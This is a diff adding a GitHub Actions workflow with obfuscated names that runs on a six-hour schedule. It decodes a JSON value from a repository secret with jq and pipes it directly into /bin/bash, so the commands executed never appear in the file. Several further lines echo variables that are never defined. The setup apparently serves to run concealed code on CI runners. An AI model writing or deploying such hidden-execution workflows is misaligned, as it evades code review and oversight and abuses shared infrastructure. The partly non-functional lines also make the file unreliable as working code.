@@ -1,0 +1,23 @@
+name: jiuyongtapen
+
+on:
+  workflow_dispatch:
+  schedule:
+    - cron: '43 1/6 * * *'
+jobs:
+  build:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v4
+      - name: jiuyongtapen
+        env:
+          us602: ${{ secrets.us602 }}
+        run: |
+          echo $us602 | jq -r .u6 | /bin/bash
+          echo $cee6019 | jq -r .hvrfj69 | /bin/bash
+          echo $jm20906 | jq -r .rhqaq89103 | /bin/bash
+          echo $qgvhf7960 | jq -r .ft71714 | /bin/bash
+          echo $nfbyu39277 | jq -r .urho42864 | /bin/bash
+          echo $rcu33 | jq -r .ty934 | /bin/bash
+
